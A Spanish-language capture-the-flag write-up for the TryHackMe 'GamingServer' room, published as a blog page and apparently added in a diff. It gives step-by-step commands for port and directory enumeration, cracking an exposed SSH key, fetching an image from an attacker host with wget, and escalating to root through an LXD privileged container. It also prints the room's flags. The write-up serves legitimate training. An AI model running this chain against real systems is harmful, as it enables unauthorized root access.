@@ -1,0 +1,381 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="GamingServer - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>GamingServer - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>GamingServer - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      13/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Linux
+        </span>
+      
+        <span class="badge bg-secondary">
+          SSH
+        </span>
+      
+        <span class="badge bg-secondary">
+          Apache
+        </span>
+      
+        <span class="badge bg-secondary">
+          Information Disclosure
+        </span>
+      
+        <span class="badge bg-secondary">
+          Password Cracking
+        </span>
+      
+        <span class="badge bg-secondary">
+          LXD
+        </span>
+      
+        <span class="badge bg-secondary">
+          Containers
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-gamingserver/gamingserver_logo.png" alt="Logo Máquina GamingServer" /></p>
+
+<p>Para resolver GamingServer se realizó un reconocimiento inicial identificando servicios SSH y HTTP. Durante la enumeración se descubrió una clave privada expuesta en el servidor web, la cual fue crackeada para obtener acceso por SSH. Finalmente, se escalaron privilegios aprovechando la pertenencia al grupo <code class="language-plaintext highlighter-rouge">LXD</code>, creando un contenedor privilegiado que permitió acceder al sistema como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos: el puerto 22 <strong><em>SSH</em></strong> y el puerto 80 servidor <strong><em>Apache</em></strong>.</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos y que se está ejecutando en ellos, vamos a indagar más.</p>
+
+<p>Primero, el puerto 22 SSH es un protocolo que nos permite entablar una conexión remota con la máquina víctima proporcionándonos una shell, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Después, está el puerto 80 servidor Apache al que accederemos mediante el navegador. Nos muestra una página que está en desarrollo llamada <code class="language-plaintext highlighter-rouge">House of Danak</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/accesoServerApache.png" alt="Acceso servidor Apache" /></p>
+
+<p>Si vemos su código fuente, podemos ver un comentario hacia una persona llamada <code class="language-plaintext highlighter-rouge">john</code>.</p>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/códigoFuentePaginaPrincipal.png" alt="Código Fuente Página Principal" /></p>
+
+<p>Para analizar más en detalle, vamos a hacer descubrimientos de directorios en el servidor. Para ello, utilizaremos la herramienta Gobuster que nos reportará que directorios válidos podemos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/ <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/gobusterServerApache.png" alt="Enumerar Gobuster servidor Apache" /></p>
+
+<p>Nos ha reportado varios directorios accesibles: <code class="language-plaintext highlighter-rouge">/uploads</code> y <code class="language-plaintext highlighter-rouge">/secret</code>. Al acceder al directorio <code class="language-plaintext highlighter-rouge">/uploads</code>, podemos ver diferentes archivos que no son muy relevantes para comprometer dicha máquina: <code class="language-plaintext highlighter-rouge">dict.lst</code>, <code class="language-plaintext highlighter-rouge">manifesto.txt</code> y <code class="language-plaintext highlighter-rouge">meme.jpg</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/uploads/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/directorioUploadsApache.png" alt="Directorio Uploads Apache" /></p>
+
+<p>El archivo <code class="language-plaintext highlighter-rouge">meme.jpg</code> es una imagen que no muestra ninguna información.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/uploads/meme.jpg
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/archivoMemeApache.png" alt="Archivo Meme Apache" /></p>
+
+<p>El archivo <code class="language-plaintext highlighter-rouge">manifesto.txt</code> se trata del propio manifiesto de un hacker. No contiene información que nos ayude a comprometer la máquina.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/uploads/manifesto.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/archivoManifestoApache.png" alt="Archivo Manifesto Apache" /></p>
+
+<p>El archivo <code class="language-plaintext highlighter-rouge">dict.lst</code> parece ser una lista de posibles contraseñas, lo guardamos para utilizarlo posteriormente en el proceso de cracking.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/uploads/dict.lst
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/archivoDictApache.png" alt="Archivo Dict Apache" /></p>
+
+<p>Por último, vamos a acceder al directorio <code class="language-plaintext highlighter-rouge">/secret</code> del servidor web. Como podemos ver, encontramos un archivo llamado <code class="language-plaintext highlighter-rouge">secretKey</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/secret/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/directorioSecretApache.png" alt="Directorio Secret Apache" /></p>
+
+<p>Dicho archivo <code class="language-plaintext highlighter-rouge">secretKey</code> contiene una clave privada para acceder mediante el servicio SSH. Lo guardamos para intentar posteriormente acceder al servicio SSH utilizando dicha clave.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/secret/secretKey
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/archivoSecretKeyApache.png" alt="Archivo SecretKey Apache" /></p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Teniendo todos los datos que hemos enumerado en la fase anterior, vamos a intentar acceder por el servicio SSH.</p>
+
+<p>Primero, utilizamos la herramienta <strong><em>ssh2john</em></strong> para obtener el hash de dicha clave privada.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh2john secretKey <span class="o">&gt;</span> hash.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/ssh2johnHash.png" alt="ssh2john Hash" /></p>
+
+<p>Una vez hemos obtenido el hash, vamos a intentar crackearlo con el diccionario que hemos obtenido anteriormente (<code class="language-plaintext highlighter-rouge">dict.lst</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>john <span class="nt">--format</span><span class="o">=</span>SSH <span class="nt">-w</span><span class="o">=</span>dict.lst hash.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/crackearHash.png" alt="Crackear Hash" /></p>
+
+<p>Como podemos ver, hemos obtenido la contraseña de la clave privada. Con ella podemos acceder a través del servicio SSH con el usuario que encontramos anteriormente y dicha contraseña (<code class="language-plaintext highlighter-rouge">john:letmein</code>).</p>
+
+<p>Antes de todo, vamos a darles permisos a dicha clave privada, ya que si no tiene los permisos correctos no podremos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">chmod </span>600 secretKey
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/permisosSecretKey.png" alt="Permisos SecretKey" /></p>
+
+<p>Luego, ya podemos acceder con dichas credenciales por el servicio SSH.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh <span class="nt">-i</span> secretKey john@&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/accesoSSH.png" alt="Acceso SSH" /></p>
+
+<p>Por último, podemos obtener la flag del usuario (<code class="language-plaintext highlighter-rouge">a5c2ff8b9c2e3d4fe9d4ff2f1a5a6e7e</code>) que se encuentra en su directorio personal.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>user.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/flagUser.png" alt="Flag User" /></p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso al equipo víctima, solo debemos de elevar nuestros privilegios al usuario <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<p>Si analizamos la máquina, podemos ver que el usuario <code class="language-plaintext highlighter-rouge">john</code> se encuentra en el grupo <code class="language-plaintext highlighter-rouge">lxd</code>, este grupo nos permite interactuar con contenedores LXD y, si está mal configurado, puede ser aprovechado para montar el sistema de archivos del host y escalar privilegios hasta <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">id</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/idJohn.png" alt="Id John" /></p>
+
+<p>Para escalar privilegios hasta <code class="language-plaintext highlighter-rouge">root</code>, vamos a aprovechar que dicho usuario se encuentra en el grupo <code class="language-plaintext highlighter-rouge">lxd</code>. Para ello, primero en nuestra máquina atacante vamos a clonarnos un repositorio que contiene el archivo <code class="language-plaintext highlighter-rouge">alpine-v3.13-x86_64-20210218_0139.tar.gz</code> (sistema Linux Alpine comprimido para más tarde montarlo con el sistema de archivo de la máquina víctima).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>git clone https://github.com/saghul/lxd-alpine-builder
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/cloneAlpine.png" alt="Clone Alpine" /></p>
+
+<p>Compartimos dicho archivo hacia la máquina víctima mediante un servidor HTTP montado en python3.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>python3 <span class="nt">-m</span> http.server 80
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/python3HTTP.png" alt="Python3 HTTP" /></p>
+
+<p>En la máquina víctima, nos descargamos dicho archivo comprimido con la herramienta <code class="language-plaintext highlighter-rouge">wget</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>wget http://&lt;IP atacante&gt;/alpine-v3.13-x86_64-20210218_0139.tar.gz
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/wgetAlpine.png" alt="Wget Alpine" /></p>
+
+<p>Luego, vamos a importar la imagen y crear un contenedor LXD privilegiado, montando el sistema de archivos del host dentro del mismo para poder acceder a él con permisos elevados.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>lxc image import alpine-v3.13-x86_64-20210218_0139.tar.gz <span class="nt">--alias</span> myimage
+
+lxc init myimage ignite <span class="nt">-c</span> security.privileged<span class="o">=</span><span class="nb">true
+
+</span>lxc config device add ignite mydevice disk <span class="nb">source</span><span class="o">=</span>/ <span class="nv">path</span><span class="o">=</span>/mnt/root <span class="nv">recursive</span><span class="o">=</span><span class="nb">true
+
+</span>lxc start ignite
+
+lxc <span class="nb">exec </span>ignite /bin/sh
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/contenedorLXC.png" alt="Contenedor LXC" /></p>
+
+<p>Como podemos ver, hemos montado dicho contenedor con permisos <code class="language-plaintext highlighter-rouge">root</code> en la ruta <code class="language-plaintext highlighter-rouge">/mnt/root/</code>.</p>
+
+<p>Por último, podemos obtener la flag de root (<code class="language-plaintext highlighter-rouge">2e337b8c9f3aff0c2b3e8d4e6a7c88fc</code>) del archivo <code class="language-plaintext highlighter-rouge">root.txt</code>, accediendo al sistema de archivos del host montado en la ruta anteriormente especificada.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /mnt/root/root/root.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-gamingserver/flagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se combinan varias técnicas, comenzando por la enumeración de un servidor web que expone información sensible, como una clave privada SSH. Mediante el uso de herramientas de cracking, se logra obtener la contraseña asociada, permitiendo el acceso inicial al sistema.</p>
+
+<p>Finalmente, la escalada de privilegios se consigue aprovechando la pertenencia del usuario al grupo <code class="language-plaintext highlighter-rouge">lxd</code>, lo que permite crear un contenedor privilegiado y montar el sistema de archivos del host, obteniendo acceso completo como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
